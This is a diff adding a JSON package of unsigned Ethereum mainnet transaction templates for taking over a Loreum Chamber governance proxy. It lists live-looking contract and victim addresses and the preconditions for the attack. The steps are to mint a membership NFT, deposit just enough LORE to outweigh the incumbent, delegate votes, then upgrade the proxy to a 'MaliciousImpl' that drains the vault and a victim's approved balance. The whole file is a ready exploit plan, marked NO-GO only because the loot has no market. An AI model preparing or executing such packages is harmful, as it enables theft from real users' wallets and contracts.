@@ -1,0 +1,32 @@
+{
+  "chain_id": 1,
+  "network": "Ethereum mainnet",
+  "note": "Unsigned transaction templates only; no key, nonce or signature. Exact calldata is produced by script/Ex406LoreumTakeover.s.sol. Phase 1 and Phase 2 MUST be in different blocks (1.3.0 SEATING_DELAY = 1 block). NO-GO package (no DEX/OTC exit for LORE; realizable USD 0).",
+  "addresses": {
+    "LORE": "0x7756D245527F5f8925A537be509BF54feb2FdC99",
+    "LoreumNFT": "0xB99DEdbDe082B8Be86f06449f2fC7b9FED044E15",
+    "ChamberProxy": "0xe716690d6Ee06e83944B6eECE5ED7888c9dC692E",
+    "ChamberImpl_v130": "0x49479286057636c820b6bEBcc048c17A79C59DB4",
+    "ProxyAdmin": "0x0a1595AD586a8E9A5031f12a3232D0A1F927d349",
+    "Victim": "0xE6fB99a9977E92d0608a7DD74795a7EFfb455611"
+  },
+  "preconditions": {
+    "attacker_LORE_min_wei": "1000000000000000001",
+    "nft_mint_cost_wei": "50000000000000000",
+    "victim_allowance_to_Chamber": "2^256-1",
+    "chamber_vault_LORE_wei": "1000000000000000000",
+    "victim_LORE_wei": "369998999999999999999995"
+  },
+  "phase1_sequence": [
+    {"step": "mint membership NFT", "to": "0xB99DEdbDe082B8Be86f06449f2fC7b9FED044E15", "value_wei": "50000000000000000", "function": "publicMint(uint8)", "args": [1], "note": "tokenId 71 at pin"},
+    {"step": "approve LORE to Chamber", "to": "0x7756D245527F5f8925A537be509BF54feb2FdC99", "value_wei": "0", "function": "approve(address,uint256)", "args": ["0xe716690d6Ee06e83944B6eECE5ED7888c9dC692E", "2^256-1"]},
+    {"step": "deposit minimum working capital", "to": "0xe716690d6Ee06e83944B6eECE5ED7888c9dC692E", "value_wei": "0", "function": "deposit(uint256,address)", "args": ["1000000000000000001", "<attacker>"], "note": "mints 1000000000000000001000 shares > incumbent 1e21"},
+    {"step": "delegate shares to own tokenId", "to": "0xe716690d6Ee06e83944B6eECE5ED7888c9dC692E", "value_wei": "0", "function": "delegate(uint256,uint256)", "args": ["<tokenId>", "1000000000000000001000"]}
+  ],
+  "phase2_sequence_next_block": [
+    {"step": "deploy MaliciousImpl", "to": null, "value_wei": "0", "note": "contract returns keccak256('loreum.chamber.implementation') from CHAMBER_ID() and exposes drain(token,victim,to)"},
+    {"step": "submit upgradeAndCall", "to": "0xe716690d6Ee06e83944B6eECE5ED7888c9dC692E", "value_wei": "0", "function": "submitTransaction(uint256,address,uint256,bytes,string,uint256)", "args": ["<tokenId>", "0x0a1595AD586a8E9A5031f12a3232D0A1F927d349", 0, "abi.encodeWithSignature('upgradeAndCall(address,address,bytes)', Chamber, MaliciousImpl, drainCall)", "", 0]},
+    {"step": "execute upgradeAndCall", "to": "0xe716690d6Ee06e83944B6eECE5ED7888c9dC692E", "value_wei": "0", "function": "executeTransaction(uint256,uint256,bytes)", "args": ["<tokenId>", "<nonce>", "<same upgradeCall>"]}
+  ],
+  "expected_state_after": {"chamber_vault_LORE_wei": "0", "victim_LORE_wei": "0", "attacker_LORE_gain_net_wei": "369999999999999999999995", "realizable_usd": "0"}
+}
